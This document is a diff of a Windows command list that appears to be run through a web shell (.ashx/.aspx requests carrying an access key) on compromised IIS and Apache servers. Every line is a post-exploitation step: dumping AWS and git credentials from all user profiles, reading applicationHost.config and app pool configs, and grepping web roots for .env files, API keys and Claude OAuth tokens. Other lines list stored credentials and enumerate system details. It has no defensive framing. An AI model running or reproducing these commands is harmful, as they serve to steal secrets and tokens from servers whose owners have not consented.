@@ -3,19 +3,19 @@ GET /b244201443.ashx?k=k7Xq2mZ9rT4w&a=info
 GET /b244201443.aspx?k=k7Xq2mZ9rT4w&a=info
 (whoami) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
 (whoami & hostname) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
+(for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
+(for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
+(type %APP_POOL_CONFIG%) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
+(type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
+(type %USERPROFILE%\.aws\credentials) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (cmdkey /list) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (findstr /s /i "AIza GOCSPX apiKey apikey" C:\inetpub\*.htm C:\inetpub\*.html C:\inetpub\*.aspx) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (findstr /s /i "AIza GOCSPX sk- gsk_ xai-" C:\inetpub\*.js C:\inetpub\*.map) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (findstr /s /i "sk-ant-sid sessionKeyV3 sk-ant-oat claudeAiOauth" C:\inetpub\*.env C:\inetpub\*.json C:\inetpub\*.txt C:\inetpub\*.log C:\inetpub\*.ini C:\inetpub\*.yml C:\inetpub\*.yaml) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
-(for /d %d in (C:\Users\*) do @type "%d\.aws\credentials" 2>nul) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
-(for /d %d in (C:\Users\*) do @type "%d\.git-credentials" 2>nul) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (for /f "delims=" %f in ('findstr /s /i /m "AIza GOCSPX sk- gsk_ xai- sk-or- apiKey apikey api_key" C:\inetpub\*.js 2^>nul') do @if %~zf LSS 1048576 type "%f") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
-(type %APP_POOL_CONFIG%) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
-(type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
-(type %USERPROFILE%\.aws\credentials) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (for /d %d in (C:\Users\*) do @findstr /i "accessToken refreshToken claudeAiOauth" "%d\.claude\.credentials.json" 2>nul) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\Microsoft.NET\Framework64\v4.0.30319\Config\web.config) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (type C:\Windows\System32\inetsrv\config\applicationHost.config) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
@@ -41,6 +41,7 @@ whoami
 (echo KH-APPPPOOLS & dir /b C:\inetpub\temp\appPools 2>nul & echo KH-VHOSTS & dir /ad /b "C:\inetpub\vhosts" 2>nul & dir /ad /b "C:\vhosts" 2>nul & dir /ad /b "D:\inetpub\vhosts" 2>nul & dir /ad /b "D:\vhosts" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
 (for %d in (C:) do @(echo KH-DRIVE:%d & dir /ad /b %d\ 2>nul & echo KH-LOOSE:%d & dir /b /a-d %d\ 2>nul)) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
 (powershell -NoP -NonI -c "Add-Type -A System.Web; [System.Web.HttpRuntime]::AppDomainAppPath") > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
+(systeminfo | findstr /B /C:Domain) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (type "C:\Windows\System32\inetsrv\config\applicationHost.config" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
 (dir /s /b /a-d "C:\Apache24\htdocs\*.env" "C:\Apache24\htdocs\.env.*" "C:\Apache24\htdocs\web.config" "C:\Apache24\htdocs\appsettings*.json" "C:\Apache24\htdocs\secrets.json" "C:\Apache24\htdocs\wp-config.php" "C:\Apache24\htdocs\config.php" "C:\Apache24\htdocs\configuration.php" "C:\Apache24\htdocs\database.php" "C:\Apache24\htdocs\settings.py" "C:\Apache24\htdocs\docker-compose.yml" "C:\Apache24\htdocs\docker-compose.yaml" "C:\Apache24\htdocs\.git-credentials" "C:\Apache24\htdocs\_netrc" "C:\Apache24\htdocs\.npmrc" "C:\Apache24\htdocs\.pypirc" "C:\Apache24\htdocs\credentials" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
 (dir /s /b /a-d "C:\inetpub\wwwroot\*.env" "C:\inetpub\wwwroot\.env.*" "C:\inetpub\wwwroot\web.config" "C:\inetpub\wwwroot\appsettings*.json" "C:\inetpub\wwwroot\secrets.json" "C:\inetpub\wwwroot\wp-config.php" "C:\inetpub\wwwroot\config.php" "C:\inetpub\wwwroot\configuration.php" "C:\inetpub\wwwroot\database.php" "C:\inetpub\wwwroot\settings.py" "C:\inetpub\wwwroot\docker-compose.yml" "C:\inetpub\wwwroot\docker-compose.yaml" "C:\inetpub\wwwroot\.git-credentials" "C:\inetpub\wwwroot\_netrc" "C:\inetpub\wwwroot\.npmrc" "C:\inetpub\wwwroot\.pypirc" "C:\inetpub\wwwroot\credentials" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
